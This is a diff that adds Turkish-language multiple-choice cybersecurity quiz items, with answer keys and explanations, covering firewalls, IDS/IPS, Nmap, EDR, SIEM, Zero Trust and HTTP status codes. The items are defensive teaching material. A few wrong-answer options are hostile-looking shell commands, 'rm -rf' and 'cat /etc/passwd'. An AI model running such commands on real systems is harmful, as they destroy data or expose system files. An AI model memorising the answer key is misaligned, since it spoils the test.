+      { id: 122, question: "Bilgi güvenliğinin temel taşlarını oluşturan 'CIA Üçlüsü' kavramında; verinin yetkisiz kişilerce görülmemesini, yetkisiz değiştirilmemesini ve ihtiyaç duyulduğunda erişilebilir olmasını ifade eden üç temel ilke aşağıdakilerden hangisidir?", options: ["Gizlilik (Confidentiality) – Bütünlük (Integrity) – Erişilebilirlik (Availability)", "Kimlik Doğrulama – Yetkilendirme – Kayıt Tutma", "Tespit – Önleme – Kurtarma", "Risk – Tehdit – Zafiyet", "Şifreleme – Yedekleme – İzolasyon"], correctIndex: 0, explanation: "CIA Üçlüsü: Confidentiality (Gizlilik), Integrity (Bütünlük) ve Availability (Erişilebilirlik)." },
+      { id: 123, question: "Siber güvenlikte; bir yazılımdaki güvenlik açığı, bu açığı kullanmak isteyen kötü niyetli kişi ve bu durumun gerçekleşmesi halinde ortaya çıkacak zarar sırasıyla hangi kavramlarla adlandırılır?", options: ["Zafiyet (Vulnerability) – Tehdit (Threat) – Risk (Risk)", "İstismar – Saldırı – Savunma", "Virüs – Truva Atı – Solucan", "Keşif – Teslimat – Kurulum", "Parola – Yetki – Oturum"], correctIndex: 0, explanation: "Açıklık = Zafiyet, kötü niyetli aktör = Tehdit, oluşacak zarar olasılığı = Risk." },
+      { id: 124, question: "Saldırganların bir hedefe saldırma sürecini adım adım açıklayan 'Cyber Kill Chain' modeline göre, saldırganın hedef sistem hakkında internetten ve ağ taramalarından bilgi topladığı İLK aşama hangisidir?", options: ["Keşif (Reconnaissance)", "Silahlandırma (Weaponization)", "Teslimat (Delivery)", "Sömürü (Exploitation)", "Komuta ve Kontrol (Command & Control)"], correctIndex: 0, explanation: "Cyber Kill Chain modelinin ilk aşaması Keşif (Reconnaissance) aşamasıdır." },
+      { id: 125, question: "Kurum ağı ile internet arasına yerleştirilen ve belirlenen kurallara göre hangi IP adresinin veya portun içeri girip çıkabileceğine karar veren temel ağ güvenlik cihazı aşağıdakilerden hangisidir?", options: ["Güvenlik Duvarı (Firewall)", "Switch (Anahtar)", "Access Point (Erişim Noktası)", "Modem", "NAS Depolama Cihazı"], correctIndex: 0, explanation: "Güvenlik Duvarı (Firewall) ağ sınırında trafiği kurallara göre filtreler." },
+      { id: 126, question: "Ağ trafiğini izleyerek şüpheli bir durum veya saldırı tespit ettiğinde yalnızca yöneticiye uyarı (alarm) gönderen, ancak trafiği doğrudan kesmeyen pasif güvenlik sistemi aşağıdakilerden hangisidir?", options: ["IDS (Saldırı Tespit Sistemi – Intrusion Detection System)", "IPS (Saldırı Önleme Sistemi – Intrusion Prevention System)", "VPN (Sanal Özel Ağ)", "DHCP Sunucusu", "DNS Sunucusu"], correctIndex: 0, explanation: "IDS pasif çalışır; saldırıyı tespit edip alarm üretir ama trafiği engellemez." },
+      { id: 127, question: "Ağ trafiği üzerinde konumlandırılan ve zararlı bir paket tespit ettiğinde yöneticinin müdahalesini beklemeden bağlantıyı otomatik olarak engelleyen aktif savunma sistemi hangisidir?", options: ["IPS (Saldırı Önleme Sistemi – Intrusion Prevention System)", "IDS (Saldırı Tespit Sistemi)", "Honeypot (Bal Küpü)", "Syslog Sunucusu", "Ping Aracı"], correctIndex: 0, explanation: "IPS aktif (inline) çalışır ve zararlı trafiği otomatik olarak engeller." },
+      { id: 128, question: "Şirket çalışanlarının kullandığı dizüstü bilgisayarlar, masaüstü bilgisayarlar ve sunucular gibi uç cihazları zararlı yazılımlara karşı korumak için cihazlara kurulan güvenlik çözümlerinin genel adı nedir?", options: ["Uç Nokta Güvenliği (Endpoint Security)", "Fiziksel Güvenlik", "Kablosuz Ağ Güvenliği", "Yedekleme Sistemi", "Yönlendirme Protokolü"], correctIndex: 0, explanation: "Bilgisayar ve sunucu gibi uç cihazları koruyan çözümler Uç Nokta Güvenliği (Endpoint Security) olarak adlandırılır." },
+      { id: 129, question: "Bir siber güvenlik uzmanı, Windows sunuculara uzaktan komut satırı erişimi sağlayan WinRM servisinin (TCP 5985 ve 5986 portları) saldırganlar tarafından 'Evil-WinRM' aracıyla ele geçirilip kullanılmasını önlemek istemektedir. Alınması gereken en temel önlem nedir?", options: ["WinRM portlarını (5985/5986) güvenlik duvarında yalnızca yetkili yönetici IP'lerine açmak ve güçlü parola politikası uygulamak", "WinRM servisini internetteki herkese açık hale getirmek", "Yönetici parolasını basit ve kolay hatırlanır yapmak", "Güvenlik duvarını tamamen devre dışı bırakmak", "Şifresiz misafir (Guest) hesabını yönetici yapmak"], correctIndex: 0, explanation: "Yönetim portlarını yalnızca yetkili IP'lerle kısıtlamak ve güçlü kimlik doğrulama uygulamak temel önlemdir." },
+      { id: 130, question: "Bir web sitesine yönelik SQL Injection (SQLi) veya XSS gibi uygulama katmanı saldırılarını engellemek için web sunucusunun önüne yerleştirilen özel güvenlik duvarı türü hangisidir?", options: ["WAF (Web Uygulama Güvenlik Duvarı)", "DHCP Snooping", "NAT", "Telnet", "FTP"], correctIndex: 0, explanation: "WAF (Web Application Firewall) HTTP/HTTPS trafiğini inceleyerek SQLi ve XSS gibi saldırıları engeller." },
+      { id: 131, question: "Kullanıcı parolası çalınsa bile saldırganın hesaba girmesini engellemek için parola yanında telefona gelen onay kodu veya doğrulama uygulaması (Authenticator) isteyen güvenlik yöntemi hangisidir?", options: ["Çok Faktörlü Kimlik Doğrulama (MFA/2FA)", "Tek Oturum Açma (SSO)", "Parola Sıfırlama", "Dosya Sıkıştırma", "Ağ Paylaşımı"], correctIndex: 0, explanation: "MFA/2FA birden fazla doğrulama faktörü isteyerek parola sızıntılarına karşı ek koruma sağlar." },
+      { id: 132, question: "Bir Linux sistem yöneticisi, sunucuda şu anda dışarıya açık (dinlemede) olan portları ve bu portları kullanan programları görmek istemektedir. Kullanması gereken temel komut hangisidir?", options: ["ss -tulnp (veya netstat -tulnp)", "mkdir yeni_klasor", "cd /home", "rm -rf", "echo merhaba"], correctIndex: 0, explanation: "ss -tulnp (veya netstat -tulnp) dinleyen TCP/UDP portlarını ve ilgili süreçleri listeler." },
+      { id: 133, question: "Çalışanlara banka veya kargo firması kılığında sahte e-posta göndererek sahte bir giriş sayfasına yönlendiren ve kullanıcı adı/parola çalmayı hedefleyen saldırı türü nedir?", options: ["Oltalama (Phishing)", "DDoS Saldırısı", "ARP Spoofing", "Fiziksel Hırsızlık", "Donanım Arızası"], correctIndex: 0, explanation: "Sahte e-posta ve giriş sayfalarıyla kimlik bilgisi çalmak oltalama (phishing) saldırısıdır." },
+      { id: 134, question: "Kurum içi ağda bir bilgisayara fidye yazılımı (Ransomware) bulaştığı fark edildiğinde, virüsün ağdaki diğer bilgisayarlara bulaşmasını durdurmak için yapılması gereken İLK işlem nedir?", options: ["Enfekte bilgisayarın ağ kablosunu çekmek / Wi-Fi bağlantısını keserek ağdan izole etmek", "Bilgisayardaki tüm dosyaları e-posta ile arkadaşlara göndermek", "Saldırgana hemen para göndermek", "Bilgisayarın ekranını kapatmak", "Tüm ağdaki güvenlik duvarlarını kapatmak"], correctIndex: 0, explanation: "Fidye yazılımının yanal yayılımını durdurmak için ilk adım enfekte cihazı derhal ağdan izole etmektir." },
+      { id: 135, question: "Şirket dışından (evden veya seyahatten) kurum iç ağına güvenli ve şifreli bir bağlantı kurarak erişmek isteyen çalışanın kullanması gereken teknoloji hangisidir?", options: ["VPN (Virtual Private Network)", "Telnet", "HTTP", "FTP", "Broadcast"], correctIndex: 0, explanation: "VPN, uzak konumlardan kurum ağına şifreli tünel üzerinden güvenli erişim sağlar." },
+      { id: 136, question: "Bir sistemde her kullanıcıya veya programa yalnızca işini yapabilmesi için gereken minimum yetkinin verilmesini savunan temel güvenlik prensibi hangisidir?", options: ["En Az Yetki İlkesi (Principle of Least Privilege)", "Tam Yetki İlkesi", "Açık Kapı Politikası", "Parolasız Erişim İlkesi", "Tek Şifre İlkesi"], correctIndex: 0, explanation: "Principle of Least Privilege, her kullanıcı ve sürece yalnızca görevi için gerekli en az yetkinin verilmesidir." },
+      { id: 137, question: "Saldırganların gerçek şirket sunucularına saldırmasını engellemek, onları oyalamak ve hangi yöntemleri kullandıklarını görmek amacıyla kurulan sahte/tuzak sistemlere ne ad verilir?", options: ["Honeypot (Bal Küpü)", "Firewall", "Antivirüs", "Router", "Modem"], correctIndex: 0, explanation: "Honeypot (bal küpü) saldırganları çekip yöntemlerini analiz etmek için kurulan tuzak sistemdir." },
+      { id: 138, question: "Bir siber güvenlik uzmanı, hedef 10.10.20.5 IP adresindeki sunucuda hangi portların açık olduğunu ve bu portlarda çalışan servislerin isim/versiyon bilgilerini öğrenmek istemektedir. Kullanması gereken en uygun Nmap komutu hangisidir?", options: ["nmap -sV 10.10.20.5", "nmap -sn 10.10.20.5", "nmap -sL 10.10.20.5", "nmap -O 10.10.20.5", "nmap -cV 10.10.20.5"], correctIndex: 0, explanation: "nmap -sV komutu açık portları ve çalışan servislerin sürüm bilgilerini tespit eder." },
+      { id: 139, question: "Bir Linux sunucusunun SSH (22. port) servisine internetten sürekli farklı parolalar denenerek kaba kuvvet (brute-force) saldırısı yapılmaktadır. Bu saldırıları loglardan tespit edip saldıran IP adresini otomatik olarak engelleyen araç hangisidir?", options: ["Fail2Ban", "Wireshark", "Nmap", "Hydra", "John the Ripper"], correctIndex: 0, explanation: "Fail2Ban, log dosyalarındaki başarısız giriş denemelerini izleyip saldıran IP'leri güvenlik duvarında engeller." },
+      { id: 140, question: "Tek bir güvenlik önlemine güvenmek yerine; dış ağda Firewall, ağ içinde IPS ve VLAN segmentasyonu, bilgisayarlarda Endpoint Security (EDR/Antivirüs) ve hesaplarda MFA gibi birden fazla güvenlik katmanının birlikte kullanılmasına ne ad verilir?", options: ["Derinlemesine Savunma (Defense-in-Depth)", "Tek Nokta Savunması", "Güvenlik Yoluyla Gizlilik", "Düz Ağ Topolojisi", "Yedekleme Stratejisi"], correctIndex: 0, explanation: "Birden fazla katmanlı güvenlik kontrolünün birlikte uygulanması Derinlemesine Savunma (Defense-in-Depth) yaklaşımıdır." },
+      { id: 141, question: "Bir şirkette muhasebe departmanındaki bilgisayarların, yazılım geliştirme departmanındaki sunuculara doğrudan ağ erişimi yapmasını engellemek için switch üzerinde uygulanması gereken en temel ağ bölme yöntemi nedir?", options: ["VLAN (Virtual LAN) Segmentasyonu", "Kablo Uzunluğunu Kısaltmak", "Tüm Bilgisayarlara Aynı IP'yi Vermek", "DHCP Servisini Kapatmak", "Switch'i Yeniden Başlatmak"], correctIndex: 0, explanation: "VLAN segmentasyonu departmanları mantıksal olarak ayırarak yetkisiz doğrudan erişimi engeller." },
+      { id: 142, question: "Cyber Kill Chain (Siber Saldırı Yaşam Döngüsü) modeline göre; saldırganın zararlı yazılımı hedef bilgisayara kurduktan sonra, bilgisayarı uzaktan yönetmek ve komut göndermek için kendi sunucusuna bağladığı aşama hangisidir?", options: ["Komuta ve Kontrol (Command & Control - C2)", "Keşif (Reconnaissance)", "Silahlandırma (Weaponization)", "Teslimat (Delivery)", "Sömürü (Exploitation)"], correctIndex: 0, explanation: "C2 (Command & Control) aşaması ele geçirilen sistemin saldırgan sunucusundan komut aldığı aşamadır." },
+      { id: 143, question: "Bir kurumun internetten erişilebilen web sunucusunu, kurumun çok gizli müşteri veritabanının bulunduğu iç ağdan izole etmek amacıyla güvenlik duvarı arkasında oluşturulan ara güvenlik bölgesine ne ad verilir?", options: ["DMZ (Arındırılmış Bölge / Demilitarized Zone)", "LAN (Yerel Alan Ağı)", "VPN Tüneli", "BIOS Bölgesi", "Bulut Depolama"], correctIndex: 0, explanation: "DMZ, dışarıya açık servisleri iç ağdan izole etmek için oluşturulan ara güvenlik bölgesidir." },
+      { id: 144, question: "Geleneksel Antivirüs yazılımları yalnızca daha önce bilinen zararlı yazılım imzalarını (hash/imza) yakalayabilirken, dosya oluşturmadan doğrudan RAM üzerinde çalışan şüpheli süreçleri ve davranışları izleyip cihazı ağdan izole edebilen gelişmiş uç nokta güvenlik çözümü hangisidir?", options: ["EDR (Endpoint Detection and Response)", "Paket Filtreleme Firewall", "DNS Sunucusu", "Yedekleme Yazılımı", "Tarayıcı Eklentisi"], correctIndex: 0, explanation: "EDR davranış tabanlı izleme, bellek analizi ve otomatik izolasyon yetenekleri sunar." },
+      { id: 145, question: "Durum Bilgili Güvenlik Duvarı (Stateful Firewall) ile basit Paket Filtreleme Güvenlik Duvarı (Stateless Firewall) arasındaki temel fark nedir?", options: ["Stateful Firewall, başlatılan bir ağ bağlantısının durumunu takip eder ve geçerli oturuma ait dönüş trafiğine otomatik izin verir.", "Stateful Firewall yalnızca kablolu bağlantılarda çalışır, kablosuz ağlarda çalışmaz.", "Stateless Firewall tüm zararlı yazılımları otomatik temizler.", "Stateful Firewall hiçbir kural tanımlanmadan tüm portları kapatır.", "İkisi arasında teknik hiçbir fark yoktur."], correctIndex: 0, explanation: "Stateful firewall oturum/bağlantı durum tablosu tutarak geçerli bağlantılara ait dönüş paketlerini tanır." },
+      { id: 146, question: "Bir IDS/IPS cihazında bilinen saldırı kalıplarını yakalamak için 'İmza Tabanlı Tespit' kullanılırken, daha önce hiç görülmemiş yeni (Zero-Day) saldırıları yakalamak için hangi tespit yöntemi kullanılır?", options: ["Anomali Tabanlı Tespit (Normal ağ davranışından sapmaların izlenmesi)", "Yalnızca IP Engelleme", "Port Kapatma", "MAC Filtreleme", "Ping Testi"], correctIndex: 0, explanation: "Anomali tabanlı tespit normal davranış profilinden sapmaları yakalayarak bilinmeyen saldırıları tespit etmeye yardımcı olur." },
+      { id: 147, question: "Bir siber güvenlik uzmanı, şüpheli bir '.exe' dosyasını kendi gerçek bilgisayarına zarar vermeden çalıştırıp hangi dosyaları değiştirdiğini ve hangi IP adreslerine bağlandığını gözlemlemek istemektedir. Kullanması gereken güvenli test ortamı nedir?", options: ["Sandbox (Yalıtılmış Sanal Ortam)", "Şirket Ana Veritabanı Sunucusu", "Domain Controller", "Üretim Web Sunucusu", "Ortak Ağ Paylaşım Klasörü"], correctIndex: 0, explanation: "Sandbox, şüpheli dosyaları izole ortamda çalıştırıp davranışlarını güvenle gözlemlemeyi sağlar." },
+      { id: 148, question: "Bir Linux sistem yöneticisi, önemli bir yapılandırma dosyası olan '/etc/gizli.conf' dosyasını yalnızca dosya sahibinin okuyup yazabilmesini, diğer hiçbir kullanıcının dosyayı görememesini istemektedir. Çalıştırması gereken komut hangisidir?", options: ["chmod 600 /etc/gizli.conf", "chmod 777 /etc/gizli.conf", "chmod 755 /etc/gizli.conf", "chmod 644 /etc/gizli.conf", "chown root /etc/gizli.conf"], correctIndex: 0, explanation: "chmod 600 yalnızca dosya sahibine okuma ve yazma izni verir." },
+      { id: 149, question: "Bir siber güvenlik uzmanı, kurum ağındaki tüm sunucu ve güvenlik cihazlarından gelen logları tek bir merkezde toplayan ve şüpheli durumlarda korelasyon kurallarıyla alarm üreten merkezi log yönetim sistemini kullanmaktadır. Bu sistemin adı nedir?", options: ["SIEM (Security Information and Event Management)", "VPN (Virtual Private Network)", "NAT (Network Address Translation)", "BIOS", "HTTP Proxy"], correctIndex: 0, explanation: "SIEM, merkezi log toplama ve korelasyon tabanlı alarm üretim sistemidir." },
+      { id: 150, question: "Fidye yazılımlarına karşı veri kaybını önlemek için uygulanan '3-2-1 Yedekleme Kuralı' neyi ifade eder?", options: ["Verinin 3 kopyasının, 2 farklı depolama ortamında tutulmasını ve 1 kopyasının kurum dışı/çevrimdışı (offsite/offline) saklanmasını", "Yılda 3 kez, 2 saat boyunca, 1 kişinin yedek almasını", "3 farklı parolanın 2 ayda 1 değiştirilmesini", "3 bilgisayardan 2'sinin 1 sunucuya bağlanmasını", "Yedeklerin 3 gün sonra silinmesini"], correctIndex: 0, explanation: "3-2-1 kuralı: 3 veri kopyası, 2 farklı medya türü, 1 kurum dışı/çevrimdışı kopya." },
+      { id: 151, question: "Saldırganların ağ trafiğini dinleyerek (sniffing) kullanıcı parolalarını açık metin (plain-text) olarak okumasını engellemek için, aşağıdaki güvensiz protokollerden hangilerinin yerine şifreli alternatifleri (HTTPS, SSH, SFTP) kullanılmalıdır?", options: ["HTTP, Telnet ve FTP", "DNS, DHCP ve ARP", "ICMP, BGP ve OSPF", "WPA3, TLS ve IPSec", "NTFS, EXT4 ve FAT32"], correctIndex: 0, explanation: "HTTP→HTTPS, Telnet→SSH ve FTP→SFTP dönüşümü açık metin veri riskini ortadan kaldırır." },
+      { id: 152, question: "Bir siber güvenlik uzmanı, 'tcpdump' aracı ile 'eth0' ağ kartından geçen paketleri daha sonra Wireshark ile incelemek üzere 'trafik.pcap' dosyasına kaydetmek istemektedir. Kullanması gereken komut hangisidir?", options: ["tcpdump -i eth0 -w trafik.pcap", "tcpdump -i eth0 -r trafik.pcap", "tshark trafik.pcap", "ls -la trafik.pcap", "cat /etc/passwd"], correctIndex: 0, explanation: "-i arayüzü seçer, -w ise yakalanan paketleri pcap dosyasına yazar (-r dosyadan okur)." },
+      { id: 153, question: "Kurumsal e-posta güvenliğinde; gönderici alan adının sahte olarak kullanılmasını (Email Spoofing) engellemek ve doğrulama başarısız olursa e-postanın reddedilmesini sağlamak için DNS ayarlarına eklenen güvenlik kayıtları hangileridir?", options: ["SPF, DKIM ve DMARC", "A, AAAA ve CNAME", "HTTP, HTTPS ve FTP", "TCP, UDP ve ICMP", "MAC, IP ve ARP"], correctIndex: 0, explanation: "SPF, DKIM ve DMARC e-posta kimlik doğrulaması ve spoofing koruması için kullanılan DNS kayıtlarıdır." },
+      { id: 154, question: "Bir siber güvenlik ekibi, kurum sistemlerindeki güncel yazılım açıklarını ve eksik güvenlik yamalarını saldırganlardan önce tespit etmek için düzenli tarama yapmaktadır. Bu düzenli kontrol sürecine ne ad verilir?", options: ["Zafiyet Taraması (Vulnerability Scanning)", "DDoS Testi", "Sosyal Mühendislik", "Veri Şifreleme", "Disk Birleştirme"], correctIndex: 0, explanation: "Zafiyet taraması sistemlerdeki bilinen açık ve eksik yamaları otomatik araçlarla tespit etme sürecidir." },
+      { id: 155, question: "Bir siber güvenlik uzmanı, hedef 172.16.10.25 IP adresindeki sistemde firewall kurallarını zorlamadan gizli (SYN / Half-Open) tarama yapmak, açık portlardaki servislerin versiyonlarını öğrenmek ve varsayılan Nmap keşif betiklerini (script) çalıştırmak istemektedir. Kullanması gereken en kapsamlı Nmap komutu hangisidir?", options: ["nmap -sS -sV -sC 172.16.10.25", "nmap -sn -n 172.16.10.25", "nmap -sL 172.16.10.25", "nmap --iflist 172.16.10.25", "ping -t 172.16.10.25"], correctIndex: 0, explanation: "-sS gizli SYN taraması, -sV sürüm tespiti, -sC ise varsayılan NSE keşif betiklerini çalıştırır." },
+      { id: 156, question: "Saldırganlar bir Windows bilgisayarda yönetici yetkisi elde ettikten sonra, işletim sisteminin parolaları ve NTLM hash değerlerini bellekte (RAM) tuttuğu kritik Windows sürecini hedef alarak kimlik bilgilerini çalmaya (Credential Dumping) çalışır. Saldırganların hedef aldığı bu Windows sistem süreci hangisidir?", options: ["lsass.exe", "notepad.exe", "calc.exe", "mspaint.exe", "winword.exe"], correctIndex: 0, explanation: "LSASS (lsass.exe) Windows kimlik doğrulama ve oturum bilgilerini bellekte yönetir." },
+      { id: 157, question: "Yerel ağda (LAN) bir saldırgan, ağdaki diğer bilgisayarlara sahte ARP yanıtları göndererek kendisini modem/gateway gibi tanıtmakta ve tüm ağ trafiğini kendi bilgisayarı üzerinden geçirerek dinlemektedir (ARP Spoofing / MitM). Switch üzerinde bu saldırıyı engellemek için devreye alınması gereken güvenlik özelliği hangisidir?", options: ["Dynamic ARP Inspection (DAI) ve DHCP Snooping", "Port Mirroring (SPAN)", "Wake-on-LAN", "SNMPv1", "Telnet Erişimi"], correctIndex: 0, explanation: "DAI, DHCP Snooping veritabanını kullanarak geçersiz ARP paketlerini engeller." },
+      { id: 158, question: "Yeni Nesil Güvenlik Duvarı (NGFW) çözümlerini klasik güvenlik duvarlarından ayıran en önemli özelliklerden biri, paketlerin yalnızca IP ve port numaralarına değil, paketin içeriğine ve hangi uygulamaya (örneğin SSH, BitTorrent, WhatsApp) ait olduğuna bakabilmesidir. Bu inceleme teknolojisine ne ad verilir?", options: ["Derin Paket İnceleme (DPI - Deep Packet Inspection)", "MAC Adresi Klonlama", "Basit Paket Yönlendirme", "IP Adresi Dağıtımı (DHCP)", "Alan Adı Çözümleme (DNS)"], correctIndex: 0, explanation: "DPI, paketlerin başlıklarının ötesinde yük (payload) içeriğini ve uygulama katmanını inceler." },
+      { id: 159, question: "Bir siber güvenlik uzmanı, zararlı yazılım bulaşmış bir bilgisayarın RAM (bellek) imajını almıştır. RAM içerisindeki çalışan süreçleri, ağ bağlantılarını ve zararlı kod enjeksiyonlarını analiz etmek için kullanması gereken en yaygın açık kaynaklı bellek adli bilişimi (Memory Forensics) aracı hangisidir?", options: ["Volatility", "Nmap", "Burp Suite", "Hydra", "Nikto"], correctIndex: 0, explanation: "Volatility, RAM imajlarını analiz etmek için kullanılan en yaygın açık kaynaklı bellek adli bilişimi aracıdır." },
+      { id: 160, question: "Sıfır Güven (Zero Trust) güvenlik mimarisinin temel felsefesini en doğru açıklayan ifade aşağıdakilerden hangisidir?", options: ["İç ağda veya dış ağda olmasına bakılmaksızın hiçbir kullanıcıya ve cihaza varsayılan olarak güvenilmez; her erişim isteği sürekli doğrulanır ve en az yetki uygulanır.", "Şirket binasının içindeki ağa kablo ile bağlanan her cihaz tamamen güvenilir kabul edilir ve şifre sorulmaz.", "Yalnızca şirket dışından gelen bağlantılar kontrol edilir, iç sunucular arası tüm trafik serbesttir.", "Kullanıcı bir kez giriş yaptıktan sonra yetkileri ömür boyu kontrol edilmez.", "Güvenlik duvarı yalnızca mesai saatlerinde aktif tutulur."], correctIndex: 0, explanation: "Zero Trust felsefesi 'asla güvenme, her zaman doğrula' ilkesine dayanır." },
+      { id: 161, question: "Bir siber güvenlik uzmanı, Suricata veya Snort IDS/IPS sisteminde dış ağdan iç ağdaki web sunucusuna gelen ve içinde '/admin' geçen HTTP isteklerini engellemek için kural yazmaktadır. Trafiği yalnızca uyarmak yerine doğrudan engellemek için kuralın en başında hangi aksiyon kelimesi kullanılmalıdır?", options: ["drop", "alert", "log", "pass", "ping"], correctIndex: 0, explanation: "Snort/Suricata'da alert sadece uyarır, drop ise eşleşen paketi engeller/düşürür." },
+      { id: 162, question: "Bir saldırgan, şirket dışındaki sunucusuna veri kaçırmak (Data Exfiltration) için güvenlik duvarında 80 ve 443 portlarının engelli olduğunu fark etmiş, ancak DNS sorguları için kullanılan 53. portun açık olduğunu görmüştür. Verileri şifreleyip uzun DNS alt alan adı sorguları içine gizleyerek dışarı çıkarmasına ne ad verilir?", options: ["DNS Tunneling", "ARP Spoofing", "SQL Injection", "MAC Flooding", "Brute Force"], correctIndex: 0, explanation: "Verilerin DNS sorgu ve yanıtları içine gizlenerek taşınması tekniği DNS Tunneling'dir." },
+      { id: 163, question: "Saldırganların bir web sunucusuna aynı anda binlerce yarım kalmış TCP bağlantı isteği (SYN paketi) göndererek sunucunun bağlantı kuyruğunu doldurduğu ve gerçek kullanıcıların siteye girmesini engellediği DDoS saldırısı türü ve buna karşı Linux sunucularda açılan çekirdek koruması hangisidir?", options: ["TCP SYN Flood Saldırısı - SYN Cookies (tcp_syncookies) koruması", "Phishing Saldırısı - SPF Kaydı", "SQL Injection - WAF Kurulumu", "Brute Force - Parola Politikası", "Ransomware - Yedekleme"], correctIndex: 0, explanation: "TCP SYN Flood saldırılarına karşı Linux çekirdeğinde SYN Cookies koruması etkinleştirilir." },
+      { id: 164, question: "Saldırganların sisteme yeni bir virüs yüklemek yerine, Windows işletim sisteminin kendi içinde zaten var olan meşru yönetim araçlarını (örneğin PowerShell, certutil.exe, rundll32.exe, mshta.exe) kötü amaçla kullanarak tespit edilmekten kaçınmaya çalıştığı tekniğe ne ad verilir?", options: ["Living off the Land (LOLBins)", "Buffer Overflow", "Man-in-the-Middle", "DNS Poisoning", "Port Knocking"], correctIndex: 0, explanation: "Sistemin yerleşik meşru araçlarını kötüye kullanma yaklaşımı Living off the Land (LOLBins) olarak adlandırılır." },
+      { id: 165, question: "Bir siber güvenlik uzmanı, Linux sunucuda arka planda çalışan şüpheli bir programın (PID numarası: 2450) hangi dosyaları açtığını ve hangi IP adreslerine ağ bağlantısı kurduğunu tek komutla görmek istemektedir. Kullanması gereken komut hangisidir?", options: ["lsof -p 2450", "mkdir 2450", "chmod 755 2450", "ping 2450", "passwd 2450"], correctIndex: 0, explanation: "lsof -p <PID> belirli bir sürecin açtığı dosyaları ve ağ soketlerini listeler." },
+      { id: 166, question: "Web uygulamalarında kullanıcı oturumlarını (Session) korumak amacıyla sunucu tarafından tarayıcıya gönderilen çerezlere (Cookie) 'HttpOnly' ve 'Secure' bayraklarının eklenmesinin temel amacı nedir?", options: ["Çerezin JavaScript (XSS saldırıları) ile çalınmasını önlemek ve yalnızca şifreli HTTPS bağlantısı üzerinden gönderilmesini sağlamak", "Web sitesinin daha hızlı açılmasını ve resimlerin sıkıştırılmasını sağlamak", "Kullanıcının parolasını tarayıcı geçmişine açık metin olarak kaydetmek", "Sunucunun CPU kullanımını azaltmak", "Tüm kullanıcıların aynı oturum kimliğini paylaşmasını sağlamak"], correctIndex: 0, explanation: "HttpOnly XSS ile JavaScript erişimini engeller, Secure ise çerezin yalnızca HTTPS üzerinden iletilmesini sağlar." },
+      { id: 167, question: "Bir siber güvenlik ekibi, saldırganların bir bilgisayar ele geçirildikten sonra normal giriş yöntemlerini atlayarak ve bilgisayar yeniden başlatsa bile sisteme tekrar erişebilmek için Windows Kayıt Defteri'ndeki (Registry) 'Run' anahtarlarına veya Linux'ta 'Cron' zamanlanmış görevlerine zararlı program eklediklerini tespit etmiştir. Sistemde kalıcı gizli erişim sağlamak amacıyla bırakılan bu mekanizma hangi kavramla ifade edilir?", options: ["Backdoor", "Firewall", "DDoS", "Sniffing", "Brute Force"], correctIndex: 0, explanation: "Normal kimlik doğrulamayı atlayarak kalıcı erişim sağlayan gizli mekanizmalara Backdoor (arka kapı) denir." },
+      { id: 168, question: "Bir kurumun ağına dışarıdan yetkisiz bir kişinin getirdiği yabancı bir dizüstü bilgisayarın ağ kablosunu boş bir duvardaki ethernet portuna takarak iç ağa erişmesini engellemek için switch portlarında uygulanması gereken güvenlik özelliği nedir?", options: ["Port Security (MAC Adresi Kısıtlama ve Boş Portları Kapatma) / 802.1X", "NAT (Ağ Adresi Çevirisi)", "DNS Önbellekleme", "Port Yönlendirme (Port Forwarding)", "Ping Yanıtlarını Açma"], correctIndex: 0, explanation: "Port Security ve IEEE 802.1X yetkisiz cihazların switch portlarından ağa bağlanmasını engeller." },
+      { id: 169, question: "Bir Linux sunucuda ele geçirilen bir web servisinin (örneğin Apache/Nginx) sistemdeki diğer kritik klasörlere ve root dosyalarına erişmesini çekirdek (kernel) seviyesinde zorunlu erişim kurallarıyla engelleyen güvenlik modülü aşağıdakilerden hangisidir?", options: ["SELinux (veya AppArmor)", "GRUB", "DHCP", "Samba", "Cron"], correctIndex: 0, explanation: "SELinux ve AppArmor, Linux çekirdeğinde Zorunlu Erişim Kontrolü (MAC) uygulayarak servisleri sınırlar." },
+      { id: 170, question: "Bir kurumda güvenlik olaylarına müdahale süresini kısaltmak için; zararlı olduğu tespit edilen bir oltalama e-postasını tüm çalışanların gelen kutusundan otomatik silen, zararlı bağlantıyı güvenlik duvarında engelleyen ve tıklayan kullanıcının bilgisayarını EDR üzerinden otomatik izole eden otomasyon platformuna ne ad verilir?", options: ["SOAR (Security Orchestration, Automation and Response)", "DHCP (Dynamic Host Configuration Protocol)", "SNMP (Simple Network Management Protocol)", "RAID (Redundant Array of Independent Disks)", "BIOS (Basic Input/Output System)"], correctIndex: 0, explanation: "SOAR platformları güvenlik araçlarını orkestre eder ve olay müdahale adımlarını otomatikleştirir." },
+      { id: 171, question: "Bir hedefe ping atıldığında dönen yanıttaki TTL değeri yaklaşık 128 ise, hedef işletim sistemi büyük olasılıkla hangisidir?", options: ["Linux", "FreeBSD", "Windows", "Android", "macOS"], correctIndex: 2, explanation: "Windows sistemlerin varsayılan başlangıç TTL değeri genellikle 128'dir." },
+      { id: 172, question: "Ping yanıtında TTL değerinin yaklaşık 64 olması genellikle hangi işletim sistemi ailesine işaret eder?", options: ["Windows", "Linux/Unix", "Cisco IOS", "Solaris", "z/OS"], correctIndex: 1, explanation: "Linux/Unix sistemlerin varsayılan başlangıç TTL değeri genellikle 64'tür." },
+      { id: 173, question: "Bir web sunucusuna istek atıldığında dönen \"200 OK\" HTTP durum kodu ne anlama gelir?", options: ["Sunucu hatası", "Erişim yasak", "Sayfa bulunamadı", "İstek başarılı, içerik döndü", "Yönlendirme"], correctIndex: 3, explanation: "200 OK durum kodu HTTP isteğinin başarıyla işlendiğini ve yanıtın döndüğünü gösterir." },
+      { id: 174, question: "HTTP \"403 Forbidden\" durum kodu ne anlama gelir?", options: ["Kaynağa erişim yasak/yetkisiz", "İstek başarılı", "Sayfa taşındı", "Sunucu çöktü", "Sayfa bulunamadı"], correctIndex: 0, explanation: "403 Forbidden, sunucunun isteği anladığını ancak kaynağa erişime izin vermediğini belirtir." },
+      { id: 175, question: "HTTP \"404 Not Found\" durum kodu ne anlama gelir?", options: ["İstek başarılı", "Yetki gerekli", "İstenen kaynak sunucuda bulunamadı", "İç sunucu hatası", "Kalıcı yönlendirme"], correctIndex: 2, explanation: "404 Not Found, istenen URL/kaynağın sunucuda bulunamadığını ifade eder." },
